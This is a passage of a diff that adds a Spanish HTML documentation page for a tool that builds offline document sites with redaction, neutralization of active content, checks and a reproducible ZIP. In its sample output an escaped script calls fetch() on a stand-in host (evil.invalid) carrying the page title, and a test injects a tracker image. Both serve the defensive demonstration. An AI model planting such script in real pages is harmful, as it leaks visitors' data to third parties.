+              <span class="sa">f</span><span class="s2">"con sitio/index.html: </span><span class="si">{</span><span class="s1">'sitio/index.html'</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="n">names</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+
+        <span class="c1"># 4) Un sitio que no se puede entregar: alguien añade a mano una imagen remota y un enlace a una carpeta</span>
+        <span class="n">index</span> <span class="o">=</span> <span class="n">site</span> <span class="o">/</span> <span class="s2">"index.html"</span>
+        <span class="n">index</span><span class="o">.</span><span class="n">write_text</span><span class="p">(</span><span class="n">index</span><span class="o">.</span><span class="n">read_text</span><span class="p">(</span><span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span>
+            <span class="s2">"&lt;/body&gt;"</span><span class="p">,</span> <span class="s1">'&lt;img src="https://tracker.invalid/p.gif"&gt;&lt;a href="gestion-proveedores/"&gt;Proveedores&lt;/a&gt;&lt;/body&gt;'</span>
+        <span class="p">),</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span>
+        <span class="n">report</span> <span class="o">=</span> <span class="n">check_site_offline</span><span class="p">(</span><span class="n">site</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"--- Tras tocar index.html: ok=</span><span class="si">{</span><span class="n">report</span><span class="o">.</span><span class="n">ok</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="k">for</span> <span class="n">problem</span> <span class="ow">in</span> <span class="n">report</span><span class="o">.</span><span class="n">problems</span><span class="p">():</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"  </span><span class="si">{</span><span class="n">problem</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="k">try</span><span class="p">:</span>
+            <span class="n">write_site_zip</span><span class="p">(</span><span class="n">base</span> <span class="o">/</span> <span class="s2">"roto.zip"</span><span class="p">,</span> <span class="n">site</span><span class="p">)</span>
+        <span class="k">except</span> <span class="n">OfflineSiteError</span> <span class="k">as</span> <span class="n">exc</span><span class="p">:</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"OfflineSiteError: </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">exc</span><span class="o">.</span><span class="n">problems</span><span class="p">)</span><span class="si">}</span><span class="s2"> problemas; ZIP escrito: </span><span class="si">{</span><span class="p">(</span><span class="n">base</span><span class="w"> </span><span class="o">/</span><span class="w"> </span><span class="s1">'roto.zip'</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">()</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">"__main__"</span><span class="p">:</span>
+    <span class="n">asyncio</span><span class="o">.</span><span class="n">run</span><span class="p">(</span><span class="n">main</span><span class="p">())</span>
+</code></pre></div>
+<h2 id="3-explicacion-del-codigo">3. Explicación del Código<a class="headerlink" href="#3-explicacion-del-codigo" title="Permanent link">&para;</a></h2>
+<ol>
+<li><strong>Carpeta reorganizada</strong>: el sitio sale de <code>&lt;proyecto&gt;/&lt;output_folder_name&gt;/</code>, que escribe <code>Reorganizer.reorganize</code>
+   (original, <code>.md</code> y <code>.json</code> de cada documento en <code>&lt;dominio&gt;/&lt;tipo&gt;/&lt;doc&gt;/</code>)</li>
+<li><strong><code>work_dir</code></strong>: tiene que no existir o estar vacía y quedar fuera de la raíz del proyecto. Se copia ahí la carpeta
+   reorganizada y en esa copia se redacta, se neutraliza y se escriben <code>zensical.toml</code> y el sitio
+   (<code>&lt;work_dir&gt;/site</code>); el proyecto queda igual (ni <code>zensical.toml</code> ni <code>site/</code>). No se admite junto con <code>site_dir</code>, y
+   borrar <code>work_dir</code> después es cosa de quien llama</li>
+<li><strong>Redacción y neutralización</strong>: la contraseña sale como <code>«REDACTADO»</code> (<code>credentials_redacted</code>) y, con <code>offline=True</code>,
+   siempre se neutraliza el contenido activo: el <code>&lt;script&gt;</code> queda escapado (se ve como texto; <code>html</code> cuenta cada
+   etiqueta, la de apertura y la de cierre) y la imagen remota pasa a un enlace «Imagen externa», así que abrir la
+   página no avisa a nadie. <code>neutralized</code> y <code>neutralized_counts</code> dicen dónde y cuánto</li>
+<li><strong>Qué se publica</strong>: las páginas, <code>llms.txt</code> (por <code>llms_txt=True</code>) y el índice de búsqueda en JavaScript
+   (<code>search.js</code>), que es el que funciona desde <code>file://</code>. Los originales (<code>alta.txt</code>) y los <code>.json</code> de la conversión no
+   se publican con <code>offline=True</code> (<code>include_originals=True</code> los incluiría). La lista omite los recursos del tema, que
+   dependen de la versión de Zensical</li>
+<li><strong><code>check_site_offline</code></strong>: <code>ok</code> es <code>True</code> si hay páginas, está <code>search.js</code> y no hay recursos de terceros, enlaces a
+   carpetas, enlaces rotos ni contenido activo. <code>script_references</code> es informativa: el JavaScript del tema lleva URLs
+   de unpkg y jsDelivr que solo usaría bajo demanda para funciones que este sitio no activa</li>
+<li><strong>ZIP reproducible</strong>: <code>write_site_zip</code> es síncrona (desde async, <code>asyncio.to_thread</code>). Mismo <code>site/</code>, mismo SHA-256
+   (orden alfabético, fecha y permisos fijos). Lleva el sitio en <code>sitio/</code>, <code>start_server.py</code> y <code>VER_SITIO.md</code></li>
+<li><strong>Sitio que no pasa</strong>: si alguien toca el sitio después de construirlo (aquí, una imagen remota y un enlace a una
+   carpeta, que desde <code>file://</code> no abre su <code>index.html</code>), <code>check_site_offline</code> lo detecta y <code>write_site_zip</code> lanza
+   <code>OfflineSiteError</code> con los problemas (<code>exc.problems</code>) sin escribir nada</li>
+</ol>
+<h2 id="4-ejecucion-y-pruebas">4. Ejecución y Pruebas<a class="headerlink" href="#4-ejecucion-y-pruebas" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code>$<span class="w"> </span>python<span class="w"> </span>offline_site_example.py
+Construido:<span class="w"> </span>True,<span class="w"> </span>sin<span class="w"> </span>conexión:<span class="w"> </span>True,<span class="w"> </span>sitio<span class="w"> </span>en<span class="w"> </span>work_dir:<span class="w"> </span>True
+Neutralizado:<span class="w"> </span><span class="o">{</span><span class="s1">'html'</span>:<span class="w"> </span><span class="m">2</span>,<span class="w"> </span><span class="s1">'remote_images'</span>:<span class="w"> </span><span class="m">1</span><span class="o">}</span>
+Páginas<span class="w"> </span>neutralizadas:<span class="w"> </span><span class="o">[</span><span class="s1">'alta.md'</span>,<span class="w"> </span><span class="s1">'nc-2026-04.md'</span><span class="o">]</span>
+Páginas<span class="w"> </span>con<span class="w"> </span>credenciales<span class="w"> </span>redactadas:<span class="w"> </span><span class="o">[</span><span class="s1">'alta.md'</span><span class="o">]</span>
+¿Tocó<span class="w"> </span>el<span class="w"> </span>proyecto?<span class="w"> </span>False
+---<span class="w"> </span>alta.md<span class="w"> </span>en<span class="w"> </span>work_dir
+<span class="c1"># Procedimiento de homologación de proveedores</span>
+
+Alta<span class="w"> </span>de<span class="w"> </span>un<span class="w"> </span>proveedor<span class="w"> </span>y<span class="w"> </span>revisión<span class="w"> </span>anual<span class="w"> </span>de<span class="w"> </span>su<span class="w"> </span>homologacion.
+
+Acceso<span class="w"> </span>al<span class="w"> </span>portal<span class="w"> </span>de<span class="w"> </span>compras:<span class="w"> </span><span class="nv">password</span><span class="o">=</span>«REDACTADO»
+
+<span class="p">&amp;</span>lt<span class="p">;</span>script&gt;fetch<span class="o">(</span><span class="s2">"https://evil.invalid/?q="</span><span class="w"> </span>+<span class="w"> </span>document.title<span class="o">)</span><span class="p">&amp;</span>lt<span class="p">;</span>/script&gt;
+---<span class="w"> </span>nc-2026-04.md<span class="w"> </span>en<span class="w"> </span>work_dir
+<span class="c1"># Registro de no conformidad 04</span>
+
+Registro<span class="w"> </span>de<span class="w"> </span>la<span class="w"> </span>no<span class="w"> </span>conformidad<span class="w"> </span>y<span class="w"> </span>de<span class="w"> </span>la<span class="w"> </span>accion<span class="w"> </span>correctiva<span class="w"> </span>acordada.
+
+<span class="o">[</span>Imagen<span class="w"> </span>externa:<span class="w"> </span>Foto<span class="w"> </span>de<span class="w"> </span>la<span class="w"> </span>incidencia<span class="o">](</span>https://fotos.invalid/nc-04.jpg<span class="o">)</span>
+---<span class="w"> </span>Ficheros<span class="w"> </span>del<span class="w"> </span>sitio<span class="w"> </span><span class="o">(</span>sin<span class="w"> </span>los<span class="w"> </span>recursos<span class="w"> </span>del<span class="w"> </span>tema<span class="o">)</span>
+<span class="w">  </span><span class="m">404</span>.html
+<span class="w">  </span>gestion-proveedores/procedimiento/alta/alta.html
+<span class="w">  </span>index.html
+<span class="w">  </span>llms.txt
+<span class="w">  </span>mejora-continua/registro/nc-2026-04/nc-2026-04.html
+<span class="w">  </span>search.js
+<span class="w">  </span>search.json
+---<span class="w"> </span>check_site_offline:<span class="w"> </span><span class="nv">ok</span><span class="o">=</span>True<span class="w"> </span><span class="nv">páginas</span><span class="o">=</span><span class="m">4</span><span class="w"> </span>search.js<span class="o">=</span>True<span class="w"> </span><span class="nv">problemas</span><span class="o">=[]</span>
+URLs<span class="w"> </span>de<span class="w"> </span>terceros<span class="w"> </span>en<span class="w"> </span>el<span class="w"> </span>JavaScript<span class="w"> </span>del<span class="w"> </span>tema<span class="w"> </span><span class="o">(</span>informativas<span class="o">)</span>:<span class="w"> </span><span class="o">[</span><span class="s1">'cdn.jsdelivr.net'</span>,<span class="w"> </span><span class="s1">'unpkg.com'</span><span class="o">]</span>
+---<span class="w"> </span>ZIP:<span class="w"> </span>mismo<span class="w"> </span>SHA-256<span class="w"> </span>dos<span class="w"> </span>veces:<span class="w"> </span>True,<span class="w"> </span>ficheros:<span class="w"> </span>True
+Fuera<span class="w"> </span>de<span class="w"> </span>sitio/:<span class="w"> </span><span class="o">[</span><span class="s1">'VER_SITIO.md'</span>,<span class="w"> </span><span class="s1">'start_server.py'</span><span class="o">]</span>,<span class="w"> </span>con<span class="w"> </span>sitio/index.html:<span class="w"> </span>True
+---<span class="w"> </span>Tras<span class="w"> </span>tocar<span class="w"> </span>index.html:<span class="w"> </span><span class="nv">ok</span><span class="o">=</span>False
+<span class="w">  </span>Recurso<span class="w"> </span>de<span class="w"> </span>terceros<span class="w"> </span>en<span class="w"> </span>index.html:<span class="w"> </span>https://tracker.invalid/p.gif
+<span class="w">  </span>Enlace<span class="w"> </span>a<span class="w"> </span>una<span class="w"> </span>carpeta<span class="w"> </span>en<span class="w"> </span>index.html:<span class="w"> </span>gestion-proveedores/
+OfflineSiteError:<span class="w"> </span><span class="m">2</span><span class="w"> </span>problemas<span class="p">;</span><span class="w"> </span>ZIP<span class="w"> </span>escrito:<span class="w"> </span>False
+</code></pre></div>
+<p>La salida no muestra tamaños, tiempos ni el SHA-256 (cambia con la versión de Zensical), solo si dos ZIP del mismo
+sitio coinciden. Validación sintáctica: <code>python -m py_compile offline_site_example.py</code>.</p>
+<h2 id="5-referencias-relacionadas">5. Referencias Relacionadas<a class="headerlink" href="#5-referencias-relacionadas" title="Permanent link">&para;</a></h2>
+<ul>
+<li><a href="../../api/offline_site/">Referencia técnica: Sitio sin conexión</a></li>
+<li><a href="../../functional/context/#seguridad-del-sitio">Documentación funcional: Seguridad del sitio</a></li>
+<li><a href="../context-build/">Ejemplo: Construir el contexto</a></li>
+<li><a href="../ai-bundle/">Ejemplo: Paquete para IA</a> (el mismo <code>llms.txt</code>, en un ZIP para un chat de IA)</li>
+<li><a href="../export-project/">Ejemplo: Exportar un proyecto</a></li>
+</ul>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+                
+              </article>
+            </div>
+          
+          
+<script>var target=document.getElementById(location.hash.slice(1));target&&target.name&&(target.checked=target.name.startsWith("__tabbed_"))</script>
+        </div>
+        
+          <button type="button" class="md-top md-icon" data-md-component="top" hidden>
+  
+  <svg xmlns="http://www.w3.org/2000/svg" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" class="lucide lucide-circle-arrow-up" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><path d="m16 12-4-4-4 4M12 16V8"/></svg>
+  Volver al principio
+</button>
+        
+      </main>
+      
+        <footer class="md-footer">
+  
+  <div class="md-footer-meta md-typeset">
+    <div class="md-footer-meta__inner md-grid">
+      <div class="md-copyright">
+  
+    <div class="md-copyright__highlight">
+      MIT — doc_organize
+    </div>
+  
+  
+    Made with
+    <a href="https://zensical.org/" target="_blank" rel="noopener">
+      Zensical
+    </a>
+  
+</div>
+      
+    </div>
+  </div>
+</footer>
+      
+    </div>
+    <div class="md-dialog" data-md-component="dialog" role="status" aria-atomic="true">
+      <div class="md-dialog__inner md-typeset"></div>
+    </div>
+    
+    
+    
+      
+      
+      
+      
+        
+        
+      <script id="__config" type="application/json">{"annotate":null,"base":"../..","features":["navigation.tabs","navigation.sections","navigation.top","content.code.copy","search.highlight"],"redirect":null,"search":"../../assets/javascripts/workers/search.719e0d91.min.js","tags":null,"translations":{"clipboard.copied":"Copiado al portapapeles","clipboard.copy":"Copiar al portapapeles","clipboard.error":"Could not copy to clipboard","search.result.more.one":"1 más en esta página","search.result.more.other":"# más en esta página","search.result.none":"No se encontraron documentos","search.result.one":"1 documento encontrado","search.result.other":"# documentos encontrados","search.result.placeholder":"Teclee para comenzar búsqueda","search.result.term.missing":"Falta","select.version":"Seleccionar versión"},"version":null}</script>
+    
+    
+      <script src="../../assets/javascripts/bundle.6e080b7b.min.js"></script>
+      
+      
+    
+  </body>
+</html>
